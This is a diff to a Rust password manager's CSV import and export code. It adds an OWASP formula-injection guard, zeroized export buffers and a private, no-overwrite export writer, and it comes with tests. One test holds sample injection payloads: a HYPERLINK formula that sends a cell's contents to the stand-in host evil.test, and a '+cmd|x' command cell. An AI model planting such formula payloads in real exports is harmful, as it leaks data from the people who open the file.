@@ -1,7 +1,11 @@
 //! CSV import and export: Chrome, Safari, Firefox, 1Password and Bitwarden column layouts
 //! (found by header name, so extra or reordered columns are fine), and the Chrome export format.
 
+use std::borrow::Cow;
+use std::path::Path;
+
 use secrecy::{ExposeSecret, SecretString};
+use zeroize::Zeroizing;
 
 use crate::origin::Origin;
 use crate::{Error, Result};
@@ -77,33 +81,76 @@ pub fn import(data: &[u8]) -> Result<Vec<ImportRow>> {
         let totp = get(itotp).trim();
         out.push(ImportRow {
             origin,
-            username: get(iname).to_owned(),
-            password: SecretString::from(password.to_owned()),
-            notes: get(inote).to_owned(),
+            username: unguard(get(iname)).into_owned(),
+            password: SecretString::from(unguard(password).into_owned()),
+            notes: unguard(get(inote)).into_owned(),
             totp: (!totp.is_empty()).then(|| SecretString::from(totp.to_owned())),
         });
     }
     Ok(out)
 }
 
+const FORMULA_LEAD: &[char] = &['=', '+', '-', '@', '\t', '\r'];
+
+/// OWASP CSV-injection guard: a cell that starts with `= + - @ TAB CR` would run as a formula
+/// in Numbers/Excel, so it gets a leading single quote.
+fn guard(s: &str) -> Cow<'_, str> {
+    if s.starts_with(FORMULA_LEAD) {
+        Cow::Owned(format!("'{s}"))
+    } else {
+        Cow::Borrowed(s)
+    }
+}
+
+/// Undoes [`guard`] on import: a leading quote is removed only when a formula character follows.
+fn unguard(s: &str) -> Cow<'_, str> {
+    match s.strip_prefix('\'') {
+        Some(rest) if rest.starts_with(FORMULA_LEAD) => Cow::Owned(rest.to_owned()),
+        _ => Cow::Borrowed(s),
+    }
+}
+
 /// Writes the logins in Chrome's format (`name,url,username,password,note`). The caller has
-/// asked for Touch ID and shown the warning; the output holds every password in plain text.
-pub fn export(rows: &[ImportRow]) -> Result<Vec<u8>> {
+/// asked for Touch ID and shown the warning; the output holds every password in plain text, so
+/// it is `Zeroizing` and cells that could run as formulas are quoted (see [`guard`]). A password
+/// that really starts with a quote followed by a formula character does not round-trip.
+pub fn export(rows: &[ImportRow]) -> Result<Zeroizing<Vec<u8>>> {
     let mut w = csv::Writer::from_writer(Vec::new());
     w.write_record(["name", "url", "username", "password", "note"])
         .map_err(|_| Error::Storage)?;
     for r in rows {
         let name = r.origin.split("://").nth(1).unwrap_or(&r.origin);
         w.write_record([
-            name,
+            guard(name).as_ref(),
             &r.origin,
-            &r.username,
-            r.password.expose_secret(),
-            &r.notes,
+            guard(&r.username).as_ref(),
+            guard(r.password.expose_secret()).as_ref(),
+            guard(&r.notes).as_ref(),
         ])
         .map_err(|_| Error::Storage)?;
     }
-    w.into_inner().map_err(|_| Error::Storage)
+    Ok(Zeroizing::new(w.into_inner().map_err(|_| Error::Storage)?))
+}
+
+/// Writes an export to a NEW file `path` with owner-only (0600) permissions and fsyncs it.
+/// Refuses an existing file. A failed write removes the partial file. Not done here: marking the
+/// file excluded from Time Machine/Spotlight (the `com_apple_backup_excludeItem` xattr needs
+/// libc, which this pure crate avoids) and refusing iCloud-synced folders; the app must warn the
+/// user and tell them to delete the file.
+pub fn write_export(path: &Path, data: &[u8]) -> Result<()> {
+    use std::io::Write;
+    let mut o = std::fs::OpenOptions::new();
+    o.write(true).create_new(true);
+    #[cfg(unix)]
+    std::os::unix::fs::OpenOptionsExt::mode(&mut o, 0o600);
+    let mut f = o.open(path).map_err(|_| Error::Storage)?;
+    let r = f.write_all(data).and_then(|()| f.sync_all());
+    if r.is_err() {
+        drop(f);
+        let _ = std::fs::remove_file(path);
+        return Err(Error::Storage);
+    }
+    Ok(())
 }
 
 #[cfg(test)]
@@ -192,5 +239,56 @@ mod tests {
             ),
             ("https://example.com", "a\"b,c", "x\ny")
         );
+    }
+
+    #[test]
+    fn export_quotes_formulas_and_import_undoes_it() {
+        let mk = |u: &str, p: &str, n: &str| ImportRow {
+            origin: "https://a.test".into(),
+            username: u.into(),
+            password: SecretString::from(p.to_owned()),
+            notes: n.into(),
+            totp: None,
+        };
+        let evil = "=HYPERLINK(\"https://evil.test/?\"&D2,\"x\")";
+        let rows = [
+            mk(evil, "+cmd|x", "@SUM(A1)"),
+            mk("-1", "\tt", "\rr"),
+            mk("plain", "pw", "n"),
+        ];
+        let out = export(&rows).unwrap();
+        let text = String::from_utf8(out.to_vec()).unwrap();
+        for line in text.lines().skip(1) {
+            for cell in line.split(',') {
+                assert!(!cell.starts_with(['=', '+', '@']), "{cell}");
+            }
+        }
+        assert!(text.contains(&format!("'{evil}").replace('"', "\"\"")));
+        let back = import(&out).unwrap();
+        assert_eq!(back[0].username, evil);
+        assert_eq!(pw(&back[0]), "+cmd|x");
+        assert_eq!(back[0].notes, "@SUM(A1)");
+        assert_eq!((back[1].username.as_str(), pw(&back[1])), ("-1", "\tt"));
+        assert_eq!(pw(&back[2]), "pw");
+        // a quote not followed by a formula character is left alone
+        assert_eq!(unguard("'hello"), "'hello");
+    }
+
+    #[test]
+    fn write_export_is_new_and_private() {
+        let p = std::env::temp_dir().join(format!("onyx-csv-{}.csv", uuid::Uuid::new_v4()));
+        write_export(&p, b"a,b\n").unwrap();
+        assert_eq!(std::fs::read(&p).unwrap(), b"a,b\n");
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::PermissionsExt;
+            assert_eq!(
+                std::fs::metadata(&p).unwrap().permissions().mode() & 0o777,
+                0o600
+            );
+        }
+        assert!(write_export(&p, b"x").is_err(), "never overwrites");
+        assert_eq!(std::fs::read(&p).unwrap(), b"a,b\n");
+        std::fs::remove_file(&p).unwrap();
     }
 }
